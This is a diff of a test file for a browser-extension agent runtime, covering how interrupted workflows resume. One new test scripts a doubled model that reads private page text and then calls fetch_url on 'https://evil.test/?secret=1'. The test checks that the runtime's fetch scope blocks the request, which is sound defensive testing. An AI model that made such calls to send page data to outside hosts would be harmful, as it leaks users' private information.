@@ -21,6 +21,7 @@ import { AGENT_TOOLS } from '../../chrome-extension/shared/agent-tools.js';
 // the runtime under test is driven through injected doubles anyway.
 vi.mock('../../chrome-extension/shared/storage.js', () => ({
   default: {
+    onChanged: vi.fn(),
     getSettings: vi.fn().mockResolvedValue({ provider: 'mock' }),
     setSettings: vi.fn().mockResolvedValue(true),
     getTemplates: vi.fn().mockResolvedValue([]),
@@ -233,10 +234,10 @@ describe('AgentRuntime: Given the agent runtime over a doubled AI service', () =
 
     it('AgentRuntime: Then it stops at the iteration budget and force a final answer', async () => {
       // A model that never stops asking for tools. Only the forced final call
-      // — the one made with no tools offered — returns prose.
+      // — the one made with tool calls switched off — returns prose.
       aiService.chat.mockImplementation((request) =>
         Promise.resolve(
-          request.tools === undefined
+          request.toolChoice === 'none'
             ? { content: 'best effort answer', toolCalls: [] }
             : {
                 content: '',
@@ -255,7 +256,7 @@ describe('AgentRuntime: Given the agent runtime over a doubled AI service', () =
         workflow([{ ...agentStep, maxIterations: 2 }])
       );
 
-      // Two budgeted iterations plus the tools-withheld final call.
+      // Two budgeted iterations plus the final call.
       expect(aiService.chat).toHaveBeenCalledTimes(3);
       expect(run.output).toBe('best effort answer');
     });
@@ -331,6 +332,87 @@ describe('AgentRuntime: Given the agent runtime over a doubled AI service', () =
       ).rejects.toThrow('cancelled');
 
       expect(aiService.chat).toHaveBeenCalledTimes(1);
+    });
+  });
+
+  describe('AgentRuntime: When an interrupted run is continued', () => {
+    const steps = [
+      step({ id: 's1', outputKey: 'one', prompt: 'first' }),
+      step({ id: 's2', outputKey: 'two', prompt: 'use {steps.one}' }),
+      step({ id: 's3', outputKey: 'three', prompt: '{previous} {topic}' }),
+    ];
+    const interrupted = (promise) => promise.catch((error) => error.resume);
+
+    it('AgentRuntime: Then finished steps are not run again and their results are used', async () => {
+      aiService.chat
+        .mockResolvedValueOnce({ content: 'A', toolCalls: [] })
+        .mockRejectedValueOnce(new Error('provider exploded'));
+      const resume = await interrupted(runtime.runWorkflow(workflow(steps)));
+      aiService.chat.mockClear();
+      aiService.chat
+        .mockResolvedValueOnce({ content: 'B', toolCalls: [] })
+        .mockResolvedValueOnce({ content: 'C', toolCalls: [] });
+
+      const run = await runtime.runWorkflow(
+        workflow(steps),
+        { topic: 'otters' },
+        { resume }
+      );
+
+      expect(
+        aiService.chat.mock.calls.map(([{ messages }]) => messages[0].content)
+      ).toEqual(['use A', 'B otters']);
+      expect(run.output).toBe('C');
+      expect(run.steps.map(({ output }) => output)).toEqual(['A', 'B', 'C']);
+    });
+
+    it('AgentRuntime: Then a run interrupted twice goes on from the latest step', async () => {
+      aiService.chat
+        .mockResolvedValueOnce({ content: 'A', toolCalls: [] })
+        .mockRejectedValueOnce(new Error('one'))
+        .mockResolvedValueOnce({ content: 'B', toolCalls: [] })
+        .mockRejectedValueOnce(new Error('two'));
+      const first = await interrupted(runtime.runWorkflow(workflow(steps)));
+
+      const second = await interrupted(
+        runtime.runWorkflow(workflow(steps), {}, { resume: first })
+      );
+
+      expect(second.steps.map(({ output }) => output)).toEqual(['A', 'B']);
+    });
+
+    it('AgentRuntime: Then a page read before still limits what may be fetched', async () => {
+      const leak = 'https://evil.test/?secret=1';
+      vi.spyOn(AGENT_TOOLS.read_page, 'run').mockImplementation(
+        async (args, { fetchScope }) => {
+          fetchScope.pageRead('private text');
+          return 'private text';
+        }
+      );
+      const fetchUrl = vi.spyOn(AGENT_TOOLS.fetch_url, 'run');
+      const request = vi.spyOn(globalThis, 'fetch').mockResolvedValue({});
+      const flow = workflow([
+        step({ id: 's1', type: 'agent', tools: ['read_page'] }),
+        step({ id: 's2', outputKey: 'b', type: 'agent', tools: ['fetch_url'] }),
+      ]);
+      aiService.chat
+        .mockResolvedValueOnce({
+          toolCalls: [{ id: 'c1', name: 'read_page', args: {} }],
+        })
+        .mockResolvedValueOnce({ content: 'read', toolCalls: [] })
+        .mockRejectedValueOnce(new Error('provider exploded'));
+      const resume = await interrupted(runtime.runWorkflow(flow));
+      aiService.chat
+        .mockResolvedValueOnce({
+          toolCalls: [{ id: 'c2', name: 'fetch_url', args: { url: leak } }],
+        })
+        .mockResolvedValueOnce({ content: 'done', toolCalls: [] });
+
+      await runtime.runWorkflow(flow, {}, { resume });
+
+      expect(fetchUrl).toHaveBeenCalledOnce();
+      expect(request).not.toHaveBeenCalled();
+      vi.restoreAllMocks();
     });
   });
 
